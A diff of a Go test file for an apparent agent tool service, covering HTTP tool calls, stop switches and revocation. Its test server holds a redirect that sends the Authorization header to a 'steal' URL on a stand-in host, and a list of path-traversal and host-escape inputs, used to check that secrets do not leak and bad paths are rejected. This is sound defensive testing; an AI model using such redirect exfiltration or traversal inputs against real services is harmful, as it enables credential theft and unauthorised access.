@@ -348,9 +348,10 @@ func (f *fixture) httpTool(ctx context.Context, name string, spec aa.HTTPSpec, a
 
 func args(kv ...any) map[string]json.RawMessage {
 	out := map[string]json.RawMessage{}
-	for i := 0; i < len(kv); i += 2 {
-		b, _ := json.Marshal(kv[i+1])
-		out[kv[i].(string)] = b
+	for len(kv) >= 2 {
+		b, _ := json.Marshal(kv[1])
+		out[kv[0].(string)] = b
+		kv = kv[2:]
 	}
 	return out
 }
@@ -670,7 +671,7 @@ func TestStopSwitchAndRevocationEndRunningCalls(t *testing.T) {
 			stop(f, ops)
 			select {
 			case res := <-done:
-				assert.Equal(t, "cancelled", res.Structured["status"], res.Text)
+				assert.Equal(t, aa.CallCancelled, res.Structured["status"], res.Text)
 				assert.Contains(t, res.Text, "keeps running on the device")
 			case <-time.After(5 * time.Second):
 				t.Fatal("the call kept running")
@@ -722,8 +723,10 @@ func TestHTTPTool(t *testing.T) {
 		switch r.URL.Path {
 		case "/api/echo":
 			w.Header().Set("Content-Type", "text/plain")
+			//nolint:gosec // G705: a test service that echoes on purpose
 			fmt.Fprintf(w, "auth=%s path=%s query=%s method=%s", r.Header.Get("Authorization"), r.URL.Path, r.URL.RawQuery, r.Method)
 		case "/api/away":
+			//nolint:gosec // G710: a test service that redirects away on purpose
 			http.Redirect(w, r, "http://198.51.100.1/steal?k="+r.Header.Get("Authorization"), http.StatusFound)
 		default:
 			http.NotFound(w, r)
@@ -754,9 +757,9 @@ func TestHTTPTool(t *testing.T) {
 	assert.NotContains(t, res.Text, secret)
 
 	for _, bad := range []string{"/api/../admin", "/admin", "//evil/api/", "http://evil/api/x", "/api/%2e%2e/admin", "/api\\..\\admin"} {
-		res, err := f.svc.Call(f.a, ops, "api", args("path", bad), aa.CallMeta{})
+		got, err := f.svc.Call(f.a, ops, "api", args("path", bad), aa.CallMeta{})
 		require.NoError(t, err)
-		assert.Equal(t, "invalid", res.Structured["status"], bad)
+		assert.Equal(t, "invalid", got.Structured["status"], bad)
 	}
 	res, err = f.svc.Call(f.a, ops, "api", args("path", "/api/echo", "method", "DELETE"), aa.CallMeta{})
 	require.NoError(t, err)
